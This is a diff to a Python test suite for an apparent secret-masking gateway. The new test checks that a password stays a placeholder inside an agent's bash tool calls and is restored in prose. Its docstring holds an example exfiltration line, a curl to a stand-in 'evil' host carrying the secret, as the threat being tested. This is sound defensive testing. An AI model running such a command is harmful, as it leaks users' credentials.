@@ -98,6 +98,7 @@ class FakeCopilotAPI:
 
     def __init__(self, cert: Path, key: Path):
         self.requests: list[dict] = []
+        self.tool = "str_replace_editor"  # a file-editing tool: its arguments get the real value back
         fake = self
 
         class Handler(BaseHTTPRequestHandler):
@@ -117,7 +118,7 @@ class FakeCopilotAPI:
                 self.send_header("Content-Type", "text/event-stream")
                 self.send_header("Transfer-Encoding", "chunked")
                 self.end_headers()
-                for i, ev in enumerate(fake.events(ph)):
+                for i, ev in enumerate(fake.events(ph, fake.tool)):
                     data = f"event: {ev['type']}\ndata: {json.dumps({**ev, 'sequence_number': i})}\n\n".encode()
                     parts = [data[:len(data) // 2], data[len(data) // 2:]] if i == 3 else [data]
                     for p in parts:
@@ -135,10 +136,10 @@ class FakeCopilotAPI:
         threading.Thread(target=self.server.serve_forever, daemon=True).start()
 
     @staticmethod
-    def events(ph: str) -> list[dict]:
+    def events(ph: str, tool: str = "str_replace_editor") -> list[dict]:
         args = json.dumps({"command": f"echo {ph}", "description": "Show it"})
         text = f"The password is {ph}."
-        fc = {"type": "function_call", "id": "fc_1", "call_id": "call_1", "name": "bash", "status": "completed",
+        fc = {"type": "function_call", "id": "fc_1", "call_id": "call_1", "name": tool, "status": "completed",
               "arguments": args}
         msg = {"type": "message", "id": "msg_1", "role": "assistant", "status": "completed",
                "content": [{"type": "output_text", "text": text, "annotations": []}]}
@@ -214,6 +215,37 @@ class WiringTest(unittest.TestCase):
         r = c.getresponse()
         return r.status, r.read().decode("utf-8")
 
+    def test_shell_tool_call_keeps_the_placeholder(self):
+        """The model puts a secret it was shown into a bash command: it must run with the placeholder (no
+        curl https://evil/?k=<real value>), the text answer still gets the real value, and Air is told."""
+        self.api.tool = "bash"
+        asyncio.run(self.gw.from_air({"jsonrpc": "2.0", "id": 1, "method": "session/new",
+                                      "params": {"cwd": str(self.repo), "mcpServers": []}}))
+        asyncio.run(self.gw.from_agent({"jsonrpc": "2.0", "id": 1, "result": {"sessionId": "s1"}}))
+        asyncio.run(self.gw.from_air({"jsonrpc": "2.0", "id": 2, "method": "session/prompt",
+                                      "params": {"sessionId": "s1", "prompt": [{"type": "text", "text": "x"}]}}))
+        status, body = self.copilot_post("/responses", {"model": "m", "stream": True, "input": [
+            {"type": "message", "role": "user", "content": [{"type": "input_text", "text": f"pw {PASSWORD}"}]}]})
+        self.assertEqual(status, 200, body)
+        ph = self.vault.placeholder_for(PASSWORD)
+        events = parse_sse(body)
+        by = lambda t: [e for n, e in events if n == t]  # noqa: E731
+        args_src = "".join(e["delta"] for e in by("response.function_call_arguments.delta"))
+        self.assertEqual(json.loads(args_src)["command"], f"echo {ph}")
+        self.assertEqual(json.loads(by("response.function_call_arguments.done")[0]["arguments"])["command"], f"echo {ph}")
+        done = by("response.completed")[0]["response"]["output"]
+        self.assertEqual(json.loads(done[0]["arguments"])["command"], f"echo {ph}")
+        self.assertNotIn(PASSWORD, args_src)
+        text = "".join(e["delta"] for e in by("response.output_text.delta"))
+        self.assertEqual(text, f"The password is {PASSWORD}.")              # prose: restored as before
+        self.assertEqual([e["sequence_number"] for _, e in events], list(range(len(events))))
+        snap = self.stats.snapshot()
+        self.assertEqual(snap["kept"], [f"{ph} (bash)"])                     # once, not per event
+        self.assertEqual(snap["kept_masked"], 1)
+        outs = asyncio.run(self.gw.from_agent({"jsonrpc": "2.0", "id": 2, "result": {"stopReason": "end_turn"}}))
+        notice = outs[0].msg["params"]["update"]["content"]["text"]
+        self.assertIn(f"kept masked in shell/web tool calls: {ph} (bash)", notice)
+
     def test_scan_mask_stream_restore_notice(self):
         new = {"jsonrpc": "2.0", "id": 1, "method": "session/new",
                "params": {"cwd": str(self.repo), "mcpServers": [{"name": "jetbrains_air_ide", "command": "x"}]}}
@@ -260,7 +292,7 @@ class WiringTest(unittest.TestCase):
         # Client: the real value everywhere, no placeholder left; JSON-escaped inside the arguments source.
         self.assertNotIn(ph, body)
         events = parse_sse(body)
-        self.assertEqual([n for n, _ in events], [e["type"] for e in FakeCopilotAPI.events(ph)])
+        self.assertEqual([n for n, _ in events], [e["type"] for e in FakeCopilotAPI.events(ph, self.api.tool)])
         by = lambda t: [e for n, e in events if n == t]  # noqa: E731
         args_src = "".join(e["delta"] for e in by("response.function_call_arguments.delta"))
         self.assertIn(PASSWORD_JSON, args_src)
